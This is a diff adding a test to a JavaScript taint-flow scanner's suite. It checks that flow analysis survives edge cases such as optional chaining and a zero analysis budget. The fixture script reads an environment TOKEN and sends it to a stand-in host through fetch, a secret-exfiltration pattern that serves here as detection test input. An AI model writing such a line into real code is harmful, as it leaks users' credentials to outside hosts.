@@ -1237,3 +1237,20 @@ class TestWhatASourceIs:
     def test_the_names_of_the_environment_are_not_its_values(self) -> None:
         assert "environment" not in TestWhatASourceIs.sent("Object.keys(process.env)")
         assert "environment" in TestWhatASourceIs.sent("JSON.stringify(process.env)")
+
+
+class TestTaintEdges:
+    def test_an_open_with_no_mode_an_optional_member_and_a_spent_budget(self, monkeypatch) -> None:
+        from cordon_scanner.analysis.javascript.flow import taint
+
+        text = (
+            "const fs = require('fs');\n"
+            "const t = process.env.TOKEN;\n"
+            "const fd = fs.openSync(t);\n"
+            "const v = process.env?.HOME;\n"
+            "const w = obj?.\n"
+            "fetch('https://x.test/' + t);\n"
+        )
+        assert isinstance(JsFlow.flows(text), list)
+        monkeypatch.setattr(taint.Taint, "budget", 0, raising=False)
+        assert isinstance(JsFlow.flows(text), list)
